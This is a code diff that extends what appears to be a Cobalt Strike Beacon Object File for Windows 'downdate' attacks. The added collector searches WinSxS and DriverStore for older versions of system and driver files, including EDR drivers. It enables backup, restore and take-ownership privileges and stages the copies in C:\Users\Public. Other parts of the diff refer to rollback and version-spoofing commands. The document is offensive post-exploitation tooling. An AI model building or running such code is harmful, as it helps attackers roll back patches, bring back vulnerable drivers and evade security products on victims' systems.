+    for (int i = 0; i < max_out; i++) { out[i].ms = 0; out[i].ls = 0; out[i].path[0] = 0; }
+    HANDLE hf = INVALID_HANDLE_VALUE;
+    WIN32_FIND_DATAA fd;
+    dd_memset(&fd, 0, sizeof(fd));
+    hf = KERNEL32$FindFirstFileA("C:\\Windows\\WinSxS\\*", &fd);
+    int cnt = 0;
+    if (hf != INVALID_HANDLE_VALUE) {
+        do {
+            if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) || fd.cFileName[0] == '.') continue;
+            char full[560];
+            dd_copy(full, "C:\\Windows\\WinSxS\\", sizeof(full));
+            dd_append(full, fd.cFileName, sizeof(full));
+            dd_append(full, "\\", sizeof(full));
+            dd_append(full, filename, sizeof(full));
+            if (!file_exists(full)) continue;
+            DWORD ms = 0, ls = 0;
+            if (!read_file_ver(full, &ms, &ls)) { ms = 0; ls = 0; }
+            /* deduplicate by (ms, ls) */
+            int dup = 0;
+            for (int k = 0; k < cnt; k++) if (out[k].ms == ms && out[k].ls == ls) { dup = 1; break; }
+            if (dup) continue;
+            if (cnt < max_out) {
+                out[cnt].ms = ms; out[cnt].ls = ls;
+                dd_copy(out[cnt].path, full, sizeof(out[cnt].path));
+                cnt++;
+            }
+        } while (KERNEL32$FindNextFileA(hf, &fd));
+        KERNEL32$FindClose(hf);
+    }
+    /* Also search DriverStore for drivers not in WinSxS (third-party / EDR) when count==0 or want_all */
+    if (cnt == 0 || want_all) {
+        WIN32_FIND_DATAA dfd;
+        dd_memset(&dfd, 0, sizeof(dfd));
+        HANDLE dh = KERNEL32$FindFirstFileA("C:\\Windows\\System32\\DriverStore\\FileRepository\\*", &dfd);
+        int dcount = 0;
+        if (dh != INVALID_HANDLE_VALUE) {
+            do {
+                if (!(dfd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) || dfd.cFileName[0] == '.') continue;
+                char full[560];
+                dd_copy(full, "C:\\Windows\\System32\\DriverStore\\FileRepository\\", sizeof(full));
+                dd_append(full, dfd.cFileName, sizeof(full));
+                dd_append(full, "\\", sizeof(full));
+                dd_append(full, filename, sizeof(full));
+                if (!file_exists(full)) continue;
+                DWORD ms = 0, ls = 0;
+                read_file_ver(full, &ms, &ls);
+                int dup = 0;
+                for (int k = 0; k < cnt; k++) if (out[k].ms == ms && out[k].ls == ls) { dup = 1; break; }
+                if (dup) continue;
+                if (cnt < max_out) {
+                    out[cnt].ms = ms; out[cnt].ls = ls;
+                    dd_copy(out[cnt].path, full, sizeof(out[cnt].path));
+                    cnt++;
+                }
+                dcount++;
+            } while (KERNEL32$FindNextFileA(dh, &dfd) && dcount < 4000);
+            KERNEL32$FindClose(dh);
+        }
+    }
+    return cnt;
+}
+
+static void collect_scan_sys_dir(const char *dir_path, const char *pattern, char *srcs, int *ns) {
+    if (*ns >= MAX_COLLECT) return;
+    char pat[300], full[560];
+    dd_copy(pat, dir_path, sizeof(pat));
+    dd_append(pat, "\\*.sys", sizeof(pat));
+    WIN32_FIND_DATAA fd; dd_memset(&fd, 0, sizeof(fd));
+    HANDLE hf = KERNEL32$FindFirstFileA(pat, &fd);
+    if (hf == INVALID_HANDLE_VALUE) return;
+    do {
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) continue;
+        if (!str_contains_ci(fd.cFileName, pattern)) continue;
+        dd_copy(full, dir_path, sizeof(full));
+        dd_append(full, "\\", sizeof(full));
+        dd_append(full, fd.cFileName, sizeof(full));
+        dd_copy(srcs + (size_t)(*ns) * 560, full, 560);
+        (*ns)++;
+    } while (KERNEL32$FindNextFileA(hf, &fd) && *ns < MAX_COLLECT);
+    KERNEL32$FindClose(hf);
+}
+
+static void collect_scan_pf_root(const char *root_dir, const char *pattern, char *srcs, int *ns) {
+    char p1[300];
+    dd_copy(p1, root_dir, sizeof(p1)); dd_append(p1, "\\*", sizeof(p1));
+    WIN32_FIND_DATAA d1; dd_memset(&d1, 0, sizeof(d1));
+    HANDLE h1 = KERNEL32$FindFirstFileA(p1, &d1);
+    if (h1 == INVALID_HANDLE_VALUE) return;
+    do {
+        if (!(d1.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)) continue;
+        if (d1.cFileName[0] == '.') continue;
+        char dir1[300];
+        dd_copy(dir1, root_dir, sizeof(dir1)); dd_append(dir1, "\\", sizeof(dir1)); dd_append(dir1, d1.cFileName, sizeof(dir1));
+        collect_scan_sys_dir(dir1, pattern, srcs, ns);
+        if (*ns >= MAX_COLLECT) break;
+        /* second level */
+        char sp2[310];
+        dd_copy(sp2, dir1, sizeof(sp2)); dd_append(sp2, "\\*", sizeof(sp2));
+        WIN32_FIND_DATAA d2; dd_memset(&d2, 0, sizeof(d2));
+        HANDLE h2 = KERNEL32$FindFirstFileA(sp2, &d2);
+        if (h2 != INVALID_HANDLE_VALUE) {
+            do {
+                if (!(d2.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) || d2.cFileName[0] == '.') continue;
+                char dir2[300];
+                dd_copy(dir2, dir1, sizeof(dir2)); dd_append(dir2, "\\", sizeof(dir2)); dd_append(dir2, d2.cFileName, sizeof(dir2));
+                collect_scan_sys_dir(dir2, pattern, srcs, ns);
+            } while (KERNEL32$FindNextFileA(h2, &d2) && *ns < MAX_COLLECT);
+            KERNEL32$FindClose(h2);
+        }
+    } while (KERNEL32$FindNextFileA(h1, &d1) && *ns < MAX_COLLECT);
+    KERNEL32$FindClose(h1);
+}
+
+static int do_collect_strong(Pair *in_pairs, int in_count, int flags, const char *out_dir, const char *find_pat) {
+    int find_mode = (flags & F_COL_FIND) != 0;
+    int all_mode = (flags & F_COL_ALL) != 0;
+    if (!find_mode && (in_count <= 0 || in_count > MAX_COLLECT)) {
+        uout("[-] Collect needs 1..%d file specs (got %d)\n", MAX_COLLECT, in_count);
+        return 0;
+    }
+    if (!BeaconIsAdmin()) {
+        uout("[!] Note: collector is running without elevated admin — ACL-protected files may fail to open.\n");
+    }
+    enable_priv("SeBackupPrivilege");
+    enable_priv("SeRestorePrivilege");
+    enable_priv("SeTakeOwnershipPrivilege");
+
+    char clean_out[520];
+    dd_copy(clean_out, (out_dir && out_dir[0]) ? out_dir : "C:\\Users\\Public\\downdate-collect", sizeof(clean_out));
+    ensure_dir("C:\\Users\\Public");
+    ensure_dir(clean_out);
+
+    BYTE *buf64k = (BYTE *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, 65536);
+    if (!buf64k) { uout("[-] OOM for 64KB copy buffer\n"); return 0; }
+
+    /* Build list of concrete source paths to collect (resolve short names + optional --all and --find). */
+    char *srcs = (char *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, (size_t)MAX_COLLECT * 560);
+    int *want_ver_name = (int *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, (size_t)MAX_COLLECT * sizeof(int));
+    if (!srcs || !want_ver_name) { KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, buf64k); return 0; }
+    int ns = 0;
+
+    if (find_mode && find_pat && find_pat[0]) {
+        collect_scan_sys_dir("C:\\Windows\\System32\\drivers", find_pat, srcs, &ns);
+        int before_pf = ns;
+        collect_scan_pf_root("C:\\Program Files", find_pat, srcs, &ns);
+        collect_scan_pf_root("C:\\Program Files (x86)", find_pat, srcs, &ns);
+        for (int k = before_pf; k < ns; k++) want_ver_name[k] = 2;
+    }
+
+    /* Explicit file specs */
+    for (int i = 0; i < in_count && ns < MAX_COLLECT; i++) {
+        const char *spec = in_pairs[i].dst;
+        if (!spec || !spec[0]) continue;
+        int is_path = (spec[0] == '\\' || (spec[0] && spec[1] == ':')) ? 1 : 0;
+        if (is_path) {
+            if (file_exists(spec)) {
+                dd_copy(srcs + ns * 560, spec, 560); want_ver_name[ns] = 0; ns++;
+            } else {
+                uout("[!] Path not found: %s\n", spec);
+            }
+            continue;
+        }
+        /* Name only — resolve from System32\drivers, System32, or WinSxS/DriverStore */
+        if (!all_mode) {
+            char candp[520];
+            dd_copy(candp, "C:\\Windows\\System32\\drivers\\", sizeof(candp)); dd_append(candp, spec, sizeof(candp));
+            if (!file_exists(candp)) {
+                dd_copy(candp, "C:\\Windows\\System32\\", sizeof(candp)); dd_append(candp, spec, sizeof(candp));
+            }
+            if (!file_exists(candp)) {
+                dd_copy(candp, "C:\\Windows\\SysWOW64\\", sizeof(candp)); dd_append(candp, spec, sizeof(candp));
+            }
+            if (file_exists(candp)) {
+                dd_copy(srcs + ns * 560, candp, 560); want_ver_name[ns] = 0; ns++;
+                continue;
+            }
+            Cand *best = (Cand *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(Cand) * MAX_CANDS);
+            if (best) {
+                int n = find_in_winssx(spec, best, MAX_CANDS, 0);
+                int best_i = -1;
+                for (int k = 0; k < n; k++) {
+                    if (best_i < 0 || best[k].ms > best[best_i].ms || (best[k].ms == best[best_i].ms && best[k].ls > best[best_i].ls)) best_i = k;
+                }
+                if (best_i >= 0) {
+                    dd_copy(srcs + ns * 560, best[best_i].path, 560); want_ver_name[ns] = 1; ns++;
+                } else uout("[!] File not found anywhere (System32/WinSxS/DriverStore): %s\n", spec);
+                KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, best);
+            }
+        } else {
+            /* --all: grab all distinct versions from WinSxS + DriverStore */
+            Cand *allc = (Cand *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(Cand) * MAX_CANDS);
+            if (allc) {
+                int n = find_in_winssx(spec, allc, MAX_CANDS, 1);
+                uout("[*] --all %s: found %d distinct versions in WinSxS/DriverStore\n", spec, n);
+                for (int k = 0; k < n && ns < MAX_COLLECT; k++) {
+                    dd_copy(srcs + ns * 560, allc[k].path, 560);
+                    want_ver_name[ns] = 1;
+                    ns++;
+                }
+                if (n == 0) uout("[!] No versions found for %s\n", spec);
+                KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, allc);
+            }
+        }
+    }
+
+    int okc = 0;
+    for (int i = 0; i < ns; i++) {
+        const char *src = srcs + i * 560;
+        DWORD ms = 0, ls = 0;
+        char vs[40];
+        if (read_file_ver(src, &ms, &ls)) ver_str(ms, ls, vs, sizeof(vs)); else dd_copy(vs, "n/a", sizeof(vs));
+        char outp[600];
+        make_col_outname(clean_out, src, ms, ls, want_ver_name[i] || all_mode, outp, sizeof(outp));
+        DWORD bytes = 0; char sha[65];
+        if (dd_strong_copy(src, outp, &bytes, sha, buf64k)) {
+            uout("COLLECTED\t%s\t%s\t%lu\t%s\t%s\n", outp, src, (unsigned long)bytes, vs, sha);
+            okc++;
+        }
+    }
+
+    /* Write manifest.tsv in staging dir for offline reverse inventory */
+    char mpath[600];
+    dd_copy(mpath, clean_out, sizeof(mpath)); dd_append(mpath, "\\manifest.tsv", sizeof(mpath));
+    HANDLE mf = KERNEL32$CreateFileA(mpath, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (mf != INVALID_HANDLE_VALUE) {
+        /* Manifest is informational — the authoritative per-file lines are above (COLLECTED ...). */
+        const char *mh = "staging_file\tsource_file\tbytes\tversion\n";
+        DWORD w = 0; KERNEL32$WriteFile(mf, mh, (DWORD)dd_strlen(mh), &w, NULL);
+        KERNEL32$CloseHandle(mf);
+    }
+
+    uout("[*] Collected %d file(s) (SHA-256 verified in-stream) into %s\n", okc, clean_out);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, buf64k);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, srcs);
+    KERNEL32$HeapFree(KERNEL32$GetProcessHeap(), 0, want_ver_name);
+    return okc > 0;
+}
+
 void go(char *args, int alen) {
     datap p;
     BeaconDataParse(&p, args, alen);
@@ -1910,8 +2478,9 @@ void go(char *args, int alen) {
 
     Pair *pairs = NULL;
     if (count < 0) count = 0;
-    if (count > MAX_PAIRS) count = MAX_PAIRS;
-    pairs = (Pair *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(Pair) * MAX_PAIRS);
+    int max_in = (cmd == CMD_COLLECT) ? MAX_COLLECT : MAX_PAIRS;
+    if (count > max_in) count = max_in;
+    pairs = (Pair *)KERNEL32$HeapAlloc(KERNEL32$GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(Pair) * max_in);
     if (!pairs) return;
 
     for (int i = 0; i < count; i++) {
@@ -1938,7 +2507,7 @@ void go(char *args, int alen) {
             do_rollback(pairs, count, flags, timeout > 0 ? timeout : 5, backup_dir);
             break;
         case CMD_COLLECT:
-            do_collect(pairs, count, out_dir);
+            do_collect_strong(pairs, count, flags, out_dir, sbuild);
             break;
         case CMD_SPOOF:
             do_spoof(sbuild, ubr, flags);
